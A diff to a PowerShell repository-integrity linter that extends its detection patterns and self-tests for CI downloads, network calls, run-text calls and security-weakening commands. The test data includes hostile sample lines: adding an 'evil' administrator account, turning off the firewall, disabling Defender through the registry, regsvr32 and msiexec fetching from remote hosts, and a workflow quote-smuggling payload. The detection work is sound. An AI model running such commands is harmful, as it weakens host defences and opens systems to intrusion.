@@ -61,6 +61,9 @@ $script:OkExtensions = @('.ps1', '.bat', '.cmd', '.txt', '.md', '.yml', '.json')
 $script:OkNames = @('.gitignore', '.gitattributes')
 # A .json file is a settings file some tool reads and acts on (an editor's
 # tasks, an assistant's hooks, a dev container): each one is named here.
+# A batch file is a program nothing here reads for what it reaches (the two
+# below have tools\lint_readonly.ps1): each one is named.
+$script:OkBatFiles = @('doze_sec.bat', 'doze_sec_noAdmin.bat')
 $script:OkJsonFiles = @(
     '.claude/launch.json'            # one preview entry: a local web server over the report folder
 )
@@ -123,6 +126,10 @@ function Get-KindDefect {
     if ($name.EndsWith('.json', [StringComparison]::Ordinal)) {
         foreach ($j in $script:OkJsonFiles) { if ([string]::Equals([string]$Path, $j, 'Ordinal')) { return '' } }
         return "a '.json' file that is not on the list -- an editor, an assistant or a dev container reads such a file and runs what it says"
+    }
+    if ($name.EndsWith('.bat', [StringComparison]::Ordinal) -or $name.EndsWith('.cmd', [StringComparison]::Ordinal)) {
+        foreach ($j in $script:OkBatFiles) { if ([string]::Equals([string]$Path, $j, 'Ordinal')) { return '' } }
+        return "a batch file that is not on the list -- no rule of this check reads what a batch file runs or reaches"
     }
     if ($name.EndsWith('.yml', [StringComparison]::Ordinal) -and ([string]$Path -cnotmatch '\A\.github/workflows/[A-Za-z0-9_\-]+\.yml\z')) { return "a '.yml' file outside .github/workflows/ -- GitHub reads some of those (an action, a bot's settings) and this check reads none" }
     $dot = $name.LastIndexOf('.')
@@ -253,6 +260,7 @@ function Get-WorkflowDefects {
     $permAt = New-Object System.Collections.Generic.List[int]
     $bodyCol = -1
     $top = ''
+    $listOk = $false
     for ($i = 0; $i -lt $lines.Count; $i++) {
         $l = [string]$lines[$i]
         $n = $i + 1
@@ -280,7 +288,11 @@ function Get-WorkflowDefects {
         # --- structure: one of the shapes, or a defect ---
         $km = [regex]::Match($l, '\A( *)(- )?([A-Za-z0-9_\-]+):(?: (.*))?\z')
         if (-not $km.Success) {
-            if ($l -cnotmatch '\A +- (''[A-Za-z0-9_.*/\-]+''|"[A-Za-z0-9_.*/\-]+"|[A-Za-z0-9_.*/\-]+)\z') {
+            if ($l -cmatch '\A +- (''[A-Za-z0-9_.*/\-]+''|"[A-Za-z0-9_.*/\-]+"|[A-Za-z0-9_.*/\-]+)\z') {
+                # 'on:' may be written as a list too, and a list item is
+                # read by no rule below: allowed under branches: and paths:.
+                if (-not $listOk) { $out.Add("line ${n}: a list item is allowed under 'branches:' and 'paths:' only -- anywhere else (the triggers under 'on:' above all) it names something no rule here reads") }
+            } else {
                 $out.Add("line ${n}: not a line this check can read -- outside a script body a line is 'key: value' with a plain key, a plain list item, or a comment. A quoted or escaped key, a flow map, an anchor, a tab or a value carried onto the next line is refused, because each can spell something this check then does not see")
             }
             continue
@@ -289,7 +301,13 @@ function Get-WorkflowDefects {
         $key = [string]$km.Groups[3].Value
         $hasVal = $km.Groups[4].Success
         $val = if ($hasVal) { [string]$km.Groups[4].Value } else { '' }
-        if ($col -eq 0) { $top = $key }
+        $listOk = ((-not $hasVal) -and ($key -ceq 'branches' -or $key -ceq 'paths'))
+        if ($col -eq 0) {
+            $top = $key
+            # 'run: |' at the left margin would make every line after it a
+            # script body to this check, and so unread.
+            if (-not (Test-InList $key @('name', 'on', 'permissions', 'concurrency', 'jobs'))) { $out.Add("line ${n}: '" + $key + "' is not one of the keys a workflow has at its left margin (name, on, permissions, concurrency, jobs)"); continue }
+        }
         $isJobId = ($top -ceq 'jobs' -and $col -eq 2 -and -not $km.Groups[2].Success)
         if ($isJobId) {
             if ($hasVal) { $out.Add("line ${n}: a job is written as its name and a block under it, nothing on the same line") }
@@ -309,6 +327,12 @@ function Get-WorkflowDefects {
             }
             elseif ($val -cmatch '\A[{&*!%@`]' -or $val -cmatch '\\\z' -or ($val -cmatch '\A"' -and $val.Contains('\')) -or ($val -cmatch '\A\[' -and $key -cne 'branches') -or $val.Contains("`t")) {
                 $out.Add("line ${n}: the value of '" + $key + "' starts or ends with something YAML acts on (a flow map, an anchor, a tag, an escape inside double quotes, a line carried on with a backslash)")
+            }
+            # A quote left open carries the value onto the next lines: YAML
+            # then reads as ONE name what this check reads as lines, and a
+            # 'run: |' among them hides the rest of the file from it.
+            elseif (($val -cmatch "\A'" -and $val -cnotmatch "\A'[^']*'( +#.*)?\z") -or ($val -cmatch '\A"' -and $val -cnotmatch '\A"[^"]*"( +#.*)?\z')) {
+                $out.Add("line ${n}: the value of '" + $key + "' opens a quote and does not close it on the same line (or holds a second quote) -- a value carried onto the next line is read differently by YAML and by this check")
             }
         }
         if ($key -ceq 'shell' -and -not (Test-InList $val $script:OkShells)) { $out.Add("line ${n}: shell '" + $val + "' is not one of " + ($script:OkShells -join ', ') + ' -- a shell line can be any command') }
@@ -361,7 +385,10 @@ function Get-WorkflowDefects {
 function Get-FetchDefect {
     param([string]$Line)
     $l = [string]$Line
-    $rx = '(?i)(\bnpm\s+(i|install|ci)\b|\bnpx\s|\bpip3?\s+install\b|\bchoco\s+install\b|\bwinget\s+install\b|\bscoop\s+install\b|\bInstall-(Module|Package|Script)\b|\bSave-Module\b|\bapt(-get)?\s+install\b|\bgo\s+install\b|\bcargo\s+install\b|\bdotnet\s+tool\b|\bgem\s+install\b|\bbrew\s+install\b|\bcurl(\.exe)?["'']?\s|\bwget(\.exe)?["'']?\s|\bgit\s+(clone|fetch|pull|submodule|remote)\b|\bdocker\s+(run|pull|build|exec|compose|load)\b|\bgh\s+(release|api|repo|run|workflow|extension)\b|/dev/tcp/|\burllib\b|\brequests\.(get|post)\b|\bnc\s+-|\bInvoke-WebRequest\b|\bInvoke-RestMethod\b|\biwr\s|\birm\s|\bStart-BitsTransfer\b|\bDownloadString\b|\bDownloadFile\b|\bbitsadmin\s+/transfer\b|\bcertutil\b.*-urlcache)'
+    # An option may stand between the program and its verb (apt-get -y
+    # install, pip -q install, git -c a=b clone).
+    $opt = '(\s+-\S+(\s+[^\s-]\S*)?)*\s+'
+    $rx = '(?i)(\bnpm' + $opt + '(i|install|ci)\b|\bnpx\s|\bpip3?' + $opt + 'install\b|\bchoco' + $opt + 'install\b|\bwinget' + $opt + 'install\b|\bscoop' + $opt + 'install\b|\bInstall-(Module|Package|Script)\b|\bSave-Module\b|\bapt(-get)?' + $opt + 'install\b|\bgo' + $opt + 'install\b|\bcargo' + $opt + 'install\b|\bdotnet\s+tool\b|\bgem' + $opt + 'install\b|\bbrew' + $opt + 'install\b|\bcurl(\.exe)?["'']?(\s|\\?\z)|\bwget(\.exe)?["'']?(\s|\\?\z)|\bgit' + $opt + '(clone|fetch|pull|submodule|remote)\b|\bdocker' + $opt + '(run|pull|build|exec|compose|load)\b|\bgh' + $opt + '(release|api|repo|run|workflow|extension)\b|/dev/tcp/|\burllib\b|\brequests\.(get|post)\b|\bnc\s+-|\bInvoke-WebRequest\b|\bInvoke-RestMethod\b|\biwr\s|\birm\s|\bStart-BitsTransfer\b|\bNet\.WebClient\b|\bNet\.Http\b|\bDownload(String|File|Data)\b|\bbitsadmin\s+/transfer\b|\bcertutil\b.*-urlcache|\bGITHUB_EVENT_PATH\b)'
     $m = [regex]::Match($l, $rx)
     if ($m.Success) { return ("CI installs or downloads something ('" + $m.Value.Trim() + "'): it runs on what the runner image and this repository hold, nothing else") }
     return ''
@@ -376,7 +403,7 @@ function Get-ScriptDoors {
     # Names are compared lower-cased by ToLowerInvariant and then by
     # character code: a language rule (Turkish i) must not hide one.
     function InList { param([string]$x, [string[]]$List) foreach ($e in $List) { if ([string]::Equals($x, $e, 'Ordinal')) { return $true } } return $false }
-    $netCmd = @('invoke-webrequest', 'iwr', 'invoke-restmethod', 'irm', 'start-bitstransfer', 'curl', 'curl.exe', 'wget', 'wget.exe', 'ftp', 'ftp.exe', 'tftp', 'tftp.exe', 'mshta', 'mshta.exe', 'ssh', 'ssh.exe', 'scp', 'scp.exe')
+    $netCmd = @('new-webserviceproxy', 'send-mailmessage', 'invoke-webrequest', 'iwr', 'invoke-restmethod', 'irm', 'start-bitstransfer', 'curl', 'curl.exe', 'wget', 'wget.exe', 'ftp', 'ftp.exe', 'tftp', 'tftp.exe', 'mshta', 'mshta.exe', 'ssh', 'ssh.exe', 'scp', 'scp.exe')
     $lookCmd = @('resolve-dnsname', 'test-netconnection', 'tnc', 'test-connection', 'nslookup', 'nslookup.exe', 'ping', 'ping.exe')
     $runCmd = @('invoke-expression', 'iex')
     $weakCmd = @('set-mppreference', 'add-mppreference', 'new-localuser', 'add-localgroupmember', 'set-netfirewallprofile', 'disable-netfirewallrule', 'set-executionpolicy', 'install-module', 'install-package', 'install-script', 'save-module', 'bitsadmin', 'bitsadmin.exe')
@@ -398,6 +425,13 @@ function Get-ScriptDoors {
         if (InList $low $lookCmd) { $doors.Add('lookup|' + $name + '|' + $ln) }
         if (InList $low $runCmd) { $doors.Add('runtext|' + $name + '|' + $ln) }
         if (InList $low $weakCmd) { $doors.Add('weaken|' + $name + '|' + $ln) }
+        # A stock program told to change an account, the firewall or a
+        # Defender policy value; and one told to fetch from an address.
+        if ((InList $low @('net', 'net.exe', 'net1', 'net1.exe')) -and $all -cmatch '\s(user|localgroup)\s.*/add\b') { $doors.Add('weaken|' + $name + ' (adds an account or a group member)|' + $ln) }
+        if ((InList $low @('netsh', 'netsh.exe')) -and $all -cmatch '\s(set|add|delete|reset)\s') { $doors.Add('weaken|' + $name + ' (changes a network or firewall setting)|' + $ln) }
+        if ((InList $low @('reg', 'reg.exe', 'set-itemproperty', 'sp', 'new-itemproperty', 'remove-itemproperty', 'rp')) -and $all -cmatch 'windows defender|windowsfirewall' -and $all -cnotmatch '\A\S+\s+query\s') { $doors.Add('weaken|' + $name + ' (writes under a Defender or firewall policy key)|' + $ln) }
+        if ((InList $low @('msiexec', 'msiexec.exe', 'regsvr32', 'regsvr32.exe', 'rundll32', 'rundll32.exe')) -and $all -cmatch 'https?:|\\\\') { $doors.Add('network|' + $name + ' (an address among its arguments)|' + $ln) }
+        if ((InList $low @('invoke-command', 'icm', 'enter-pssession', 'new-pssession')) -and $all -cmatch '\s-(cn|comp[a-z]*|connectionuri|hostname)\b') { $doors.Add('network|' + $name + ' (on another computer)|' + $ln) }
         if ((InList $low @('certutil', 'certutil.exe')) -and $all -cmatch 'urlcache|verifyctl') { $doors.Add('network|' + $name + ' (a download)|' + $ln) }
         # Compiled on the spot: the C# is text in this file, so read it for
         # the calls that reach the network.
@@ -442,9 +476,9 @@ function Get-ScriptDoors {
     }
     foreach ($m in $Ast.FindAll({ param($n) $n -is [System.Management.Automation.Language.InvokeMemberExpressionAst] }, $true)) {
         $mn = ([string]$m.Member.Extent.Text).Trim("'", '"').ToLowerInvariant()
-        $target = ([string]$m.Expression.Extent.Text).ToLowerInvariant()
+        $target = (([string]$m.Expression.Extent.Text).ToLowerInvariant() -replace '\s', '')
         if ($mn -ceq 'create' -and $target -cmatch '\A\[(system\.)?(management\.automation\.)?scriptblock\]\z') { $doors.Add('runtext|[scriptblock]::Create|' + $m.Extent.StartLineNumber) }
-        if (InList $mn @('invokescript', 'newscriptblock', 'addscript')) { $doors.Add('runtext|.' + $mn + '|' + $m.Extent.StartLineNumber) }
+        if (InList $mn @('invokescript', 'newscriptblock', 'addscript', 'getscriptblock', 'expandstring')) { $doors.Add('runtext|.' + $mn + '|' + $m.Extent.StartLineNumber) }
         if (InList $mn @('downloadstring', 'downloadfile', 'downloaddata', 'uploadstring', 'uploadfile', 'uploaddata')) { $doors.Add('network|.' + $mn + '|' + $m.Extent.StartLineNumber) }
         if ((InList $mn @('load', 'loadfrom', 'loadfile', 'unsafeloadfrom')) -and $target -cmatch 'reflection\.assembly\]\z') { $doors.Add('runtext|[Reflection.Assembly]::' + $mn + '|' + $m.Extent.StartLineNumber) }
     }
@@ -459,7 +493,10 @@ function Get-DoorDefects {
     $inHarness = $false
     foreach ($h in $script:HarnessFolders) { if ($p.StartsWith($h, [StringComparison]::Ordinal)) { $inHarness = $true } }
     foreach ($d in @($Doors)) {
-        $kind, $what, $line = ([string]$d) -split '\|', 3
+        # kind first, line last; the text between may hold a bar itself.
+        $parts = @(([string]$d) -split '\|')
+        $kind = $parts[0]; $line = $parts[-1]
+        $what = if ($parts.Count -gt 2) { $parts[1..($parts.Count - 2)] -join '/' } else { '' }
         $list = $null
         $why = ''
         switch ($kind) {
@@ -489,7 +526,7 @@ if ($SelfTest) {
     function Parse { param([string]$s) $e = $null; $t = $null; return [System.Management.Automation.Language.Parser]::ParseInput($s, [ref]$t, [ref]$e) }
 
     # 1. kinds
-    $okKinds = @('tools/a.ps1', 'doze_sec.bat', 'x.cmd', 'ThreatLists/ioc_hashes.txt', 'README.md', '.github/workflows/lint.yml', '.claude/launch.json', '.gitignore', '.gitattributes')
+    $okKinds = @('tools/a.ps1', 'doze_sec.bat', 'ThreatLists/ioc_hashes.txt', 'README.md', '.github/workflows/lint.yml', '.claude/launch.json', '.gitignore', '.gitattributes')
     T 'the kinds this repository holds are accepted' (@($okKinds | Where-Object { (Get-KindDefect $_) -ne '' }).Count -eq 0) (($okKinds | Where-Object { (Get-KindDefect $_) -ne '' }) -join ',')
     $badKinds = @('tools/a.exe', 'a.dll', 'a.scr', 'a.lnk', 'a.zip', 'a.7z', 'a.msi', 'a.js', 'a.vbs', 'a.hta', 'a.py', 'a.sh', 'a.psm1', 'a.docm', 'Makefile', 'a.PS1', 'a.ps1.exe', 'a.txt ', 'sub/.gitignore2', '.gitmodules', 'a.yaml')
     T 'a program, an archive, a shortcut, another script language or an unknown kind is refused' (@($badKinds | Where-Object { (Get-KindDefect $_) -eq '' }).Count -eq 0) (($badKinds | Where-Object { (Get-KindDefect $_) -eq '' }) -join ',')
@@ -558,7 +595,7 @@ if ($SelfTest) {
     T 'a bare expression in an if: is refused (GitHub reads it with no braces)' ((W '      - name: n' "      - if: github.event.pull_request.title == 'x'`n        name: n") -match "'if: github.event") ''
     T 'the branch name a stranger chose, read from the environment, is refused' ((W $R '          echo $GITHUB_HEAD_REF') -match 'GITHUB_HEAD_REF') ''
     $keys = @("    container: evil/image", "    services:", "    env:", "    secrets: inherit", "    strategy:", "    environment: prod", "defaults:", "    continue-on-error: true")
-    $let = @($keys | Where-Object { (W '    steps:' ($_ + "`n    steps:")) -notmatch 'is not on the list of keys' })
+    $let = @($keys | Where-Object { (W '    steps:' ($_ + "`n    steps:")) -notmatch 'is not on the list of keys|not one of the keys a workflow has at its left margin' })
     T 'a key these workflows do not use (a container, a service, env, secrets, a matrix, an environment) is refused until it is listed' ($let.Count -eq 0) ($let -join ' | ')
     T 'a shell that is not one of the four, and a runner that is not GitHub''s, are refused' ((W '      - run: |' "      - shell: python {0}`n        run: |") -match "shell 'python \{0\}'" -and (W '  j:' "  j:`n    runs-on: self-hosted") -match "runs-on 'self-hosted'") ''
     T 'a text block under any key but run:, or with an indentation number, is refused' ((W '          name: a' "          name: |`n            x") -match "allowed under 'run:' only" -and (W '      - run: |' '      - run: |2') -match "allowed under 'run:' only") ''
@@ -614,6 +651,30 @@ if ($SelfTest) {
     T 'a ping through .NET is a door; an address list and an address family are not' ((D 'tools/x.ps1' '[System.Net.NetworkInformation.Ping]::new().Send($h)') -match 'reaches the network' -and (D 'tools/x.ps1' '[System.Net.IPAddress[]]$a = @(); $f = [System.Net.Sockets.AddressFamily]::InterNetwork') -eq '') (D 'tools/x.ps1' '[System.Net.IPAddress[]]$a = @(); $f = [System.Net.Sockets.AddressFamily]::InterNetwork')
     T 'a module named outright is not run-text whatever its other arguments; one worked out at run time is' ((D 'tools/x.ps1' 'Import-Module -Name Defender -ErrorAction $ea') -eq '' -and (D 'tools/x.ps1' 'Import-Module -Name $m') -ne '' -and (D 'tools/x.ps1' 'ipmo (Join-Path $d x)') -ne '') ''
     T 'a .json file is on the list or it is not here' ((Get-KindDefect '.claude/launch.json') -eq '' -and (Get-KindDefect '.claude/settings.json') -match 'not on the list' -and (Get-KindDefect '.vscode/tasks.json') -ne '' -and (Get-KindDefect '.devcontainer/devcontainer.json') -ne '' -and (Get-KindDefect 'package.json') -ne '') ''
+    # 7. what the review of the third version walked through
+    $hid = ($good -replace "`r", '').Replace("      - name: checkout, name first`n", "      - name: 'x`nrun: |`n          y'`n        uses: evil/action@main`n      - name: checkout, name first`n")
+    T 'a quote left open, with run: at the left margin inside it, cannot hide the lines after it' (($hid -ne ($good -replace "`r", '')) -and ((@(Get-WorkflowDefects $hid) -join ' / ') -match 'opens a quote and does not close it') -and ((@(Get-WorkflowDefects $hid) -join ' / ') -match 'not one of the keys a workflow has at its left margin')) (@(Get-WorkflowDefects $hid) -join ' / ')
+    T 'a quoted value closed on its line is accepted, with a note after it too' ((W '      - name: checkout, name first' "      - name: 'checkout, name first'  # note") -eq '' -and (W '      - name: checkout, name first' '      - name: "checkout: name first"') -eq '') (W '      - name: checkout, name first' "      - name: 'checkout, name first'  # note")
+    T 'a value holding a second quote is refused' ((W '      - name: checkout, name first' "      - name: 'a' 'b") -match 'opens a quote') ''
+    $onList = @('pull_request_target', 'issue_comment', 'workflow_run', 'pull_request')
+    T 'the triggers written as a list are refused, whatever they name' (@($onList | Where-Object { (W '  pull_request:' ('  - ' + $_)) -notmatch 'a list item is allowed under' }).Count -eq 0) (W '  pull_request:' '  - pull_request_target')
+    T 'a list under branches: or paths: is accepted, quoted or not' ((W '  pull_request:' "  pull_request:`n    branches:`n      - main`n    paths:`n      - 'tools/**'`n      - doze_sec.bat") -eq '') (W '  pull_request:' "  pull_request:`n    branches:`n      - main`n    paths:`n      - 'tools/**'`n      - doze_sec.bat")
+    T 'a list item after another key has come between is refused' ((W '  pull_request:' "  pull_request:`n    branches:`n    paths:`n  push:`n      - main") -match 'a list item is allowed under') ''
+    $dl2 = @('sudo apt-get -y install nmap', 'pip -q install x', 'git -c a=b clone https://x.example/y', 'git -C sub fetch origin pull/1/head', 'curl\', '(New-Object Net.WebClient).DownloadData("https://x")', 'eval "$(jq -r .pull_request.title $GITHUB_EVENT_PATH)"', 'npm --silent ci', 'docker --debug run x')
+    T 'an option between a program and its verb hides neither; nor does a line carried on' (@($dl2 | Where-Object { (Get-FetchDefect ('          ' + $_)) -eq '' }).Count -eq 0) (($dl2 | Where-Object { (Get-FetchDefect ('          ' + $_)) -eq '' }) -join ' | ')
+    $quiet2 = @('          git -c core.quotepath=off ls-files', '          git diff --name-only', '          pip --version', '          $installed = $true', '          git log -1 --format=%H')
+    T 'the wider download rule stays quiet on ordinary lines' (@($quiet2 | Where-Object { (Get-FetchDefect $_) -ne '' }).Count -eq 0) (($quiet2 | Where-Object { (Get-FetchDefect $_) -ne '' }) -join ' | ')
+    $weak2 = @('net user evil P4ss /add', 'net.exe localgroup administrators evil /add', 'netsh advfirewall set allprofiles state off', 'reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender" /v DisableAntiSpyware /t REG_DWORD /d 1 /f', "Set-ItemProperty -Path 'HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender' -Name DisableAntiSpyware -Value 1")
+    T 'a stock program told to add an account, change the firewall or write a Defender policy value is a protection change' (@($weak2 | Where-Object { (D 'tools/x.ps1' $_) -notmatch 'plant harness only' }).Count -eq 0) (($weak2 | Where-Object { (D 'tools/x.ps1' $_) -notmatch 'plant harness only' }) -join ' | ')
+    $read2 = @('reg query "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender"', 'netsh advfirewall show allprofiles', 'net user', "Get-ItemProperty 'HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender'", 'netsh interface portproxy show all')
+    T 'the same programs asked only to read are not' (@($read2 | Where-Object { (D 'tools/x.ps1' $_) -ne '' }).Count -eq 0) (($read2 | Where-Object { (D 'tools/x.ps1' $_) -ne '' }) -join ' | ')
+    $net2 = @('New-WebServiceProxy -Uri https://x', 'Send-MailMessage -To a -From b -SmtpServer c', 'Invoke-Command -ComputerName srv { hostname }', 'msiexec /i https://x.example/a.msi /qn', 'regsvr32 /s /n /u /i:https://x.example/a.sct scrobj.dll')
+    T 'more ways of reaching another computer are doors' (@($net2 | Where-Object { (D 'tools/x.ps1' $_) -notmatch 'reaches the network' }).Count -eq 0) (($net2 | Where-Object { (D 'tools/x.ps1' $_) -notmatch 'reaches the network' }) -join ' | ')
+    $run2 = @('[ scriptblock ]::Create($t).Invoke()', '[System.Management.Automation.Language.Parser]::ParseInput($t, [ref]$a, [ref]$b).GetScriptBlock().Invoke()', '$ExecutionContext.InvokeCommand.ExpandString($t)')
+    T 'more ways of running text as code are doors' (@($run2 | Where-Object { (D 'tools/x.ps1' $_) -notmatch 'runs text as code' }).Count -eq 0) (($run2 | Where-Object { (D 'tools/x.ps1' $_) -notmatch 'runs text as code' }) -join ' | ')
+    T 'a door whose name holds a bar is still reported whole, with its line' ((@(Get-DoorDefects -Path 'tools/x.ps1' -Doors @('runtext|Import-Module $a|$b|7')) -join '') -match '\Aline 7: Import-Module \$a/\$b runs text as code') (@(Get-DoorDefects -Path 'tools/x.ps1' -Doors @('runtext|Import-Module $a|$b|7')) -join '')
+    T 'a batch file is on the list or it is not here' ((Get-KindDefect 'doze_sec.bat') -eq '' -and (Get-KindDefect 'doze_sec_noAdmin.bat') -eq '' -and (Get-KindDefect 'tools/helper.cmd') -match 'batch file that is not on the list' -and (Get-KindDefect 'tools/doze_sec.bat') -match 'not on the list' -and (Get-KindDefect 'x.bat') -match 'not on the list') ''
+
     if ($fails) { Write-Output "[FAIL] $fails lint_repo_integrity self-test expectation(s) unmet"; exit 1 }
     Write-Output '[OK] lint_repo_integrity self-test: an unknown file kind, binary content, a hidden character, a link, an unpinned or foreign action, a write permission, an unsafe trigger or expression, a kept credential, a CI download and a new network or run-text call each fail for their own reason; the ordinary forms pass.'
     exit 0
